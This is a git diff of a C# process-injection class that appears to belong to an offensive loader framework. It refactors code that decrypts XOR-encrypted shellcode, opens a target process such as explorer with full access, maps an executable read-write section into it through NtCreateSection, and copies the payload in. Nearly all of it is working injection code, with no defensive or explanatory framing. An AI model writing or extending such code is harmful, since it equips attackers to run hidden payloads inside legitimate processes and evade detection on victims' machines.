@@ -6,7 +6,7 @@ using System.ComponentModel;
 
 namespace Injection
 {
-    class ProgramNtdll
+    class ProgramNtdll : IInjectionStrategy
     {
 
         private static readonly uint SECTION_MAP_READ = 0x0004;
@@ -46,21 +46,51 @@ namespace Injection
         [DllImport("kernel32.dll", SetLastError = true)]
         public static extern IntPtr OpenProcess(uint processAccess, bool bInheritHandle, int processId);
         
-        public static void run()
+        private byte[] payload;
+        public void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
         {
-            Process[] targetProcess = Process.GetProcessesByName("explorer");
+            this.payload = CustomDecoder.DecryptRollingXORMultiSeed(encryptedPayload.shellcode, encryptedPayload.ivSeed);
+        }
+        private string processName = "explorer";
+
+        public void SetProcessName(string processName)
+        {
+            this.processName = processName;
+        }
+        public void SetDownloadUrl(string downloadUrl)
+        {
+            // This method is required by the IInjectionStrategy interface but is not used in this class.
+        }
+        public void SetPayloadName(string payloadName)
+        {
+            // This method is required by the IInjectionStrategy interface but is not used in this class.
+        }
+        public void SetPayloadType(string payloadType)
+        {
+            // This method is required by the IInjectionStrategy interface but is not used in this class.
+        }
+
+        public void SetPayloadReflectionString(string payloadReflectionString)
+        {
+            // This method is required by the IInjectionStrategy interface but is not used in this class.
+        }
+        public void run()
+        {
+            if (this.payload == null || this.payload.Length == 0)
+            {
+                Console.WriteLine("Error: Buffer is empty.");
+                return;
+            }
+            Process[] targetProcess = Process.GetProcessesByName(this.processName);
             if (targetProcess.Length == 0)
             {
-                Console.WriteLine("Explorer process not found.");
+                Console.WriteLine($"{this.processName} process not found.");
                 return;
             }
             IntPtr hremoteProcess = OpenProcess(0x001F0FFF, false, targetProcess[0].Id);
             IntPtr hlocalProcess = Process.GetCurrentProcess().Handle;
 
-            {payload}
-            CustomDecoder.DecryptRollingXORMultiSeed(buf);
-
-            int len = buf.Length;
+            int len = this.payload.Length;
             uint bufferLength = (uint)len;
             IntPtr sectionHandler = new IntPtr(); 
             long createSection = (int)NtCreateSection(ref sectionHandler, SECTION_MAP_READ | SECTION_MAP_WRITE | SECTION_MAP_EXECUTE,IntPtr.Zero,ref bufferLength,PAGE_EXECUTE_READWRITE,SEC_COMMIT,IntPtr.Zero);
@@ -84,7 +114,7 @@ namespace Injection
             UInt64 remoteBaseAddrInt = UInt64.Parse(remoteBaseAddrString); //String -> Integer
             string remoteBaseAddHex = remoteBaseAddrInt.ToString("x"); //Integer -> Hex
 
-            Marshal.Copy(buf, 0, localBaseAddress, buf.Length);
+            Marshal.Copy(this.payload, 0, localBaseAddress, this.payload.Length);
             List<int> threadList = new List<int>();
             ProcessThreadCollection threadsBefore = Process.GetProcessById(targetProcess[0].Id).Threads;
             foreach (ProcessThread thread in threadsBefore)
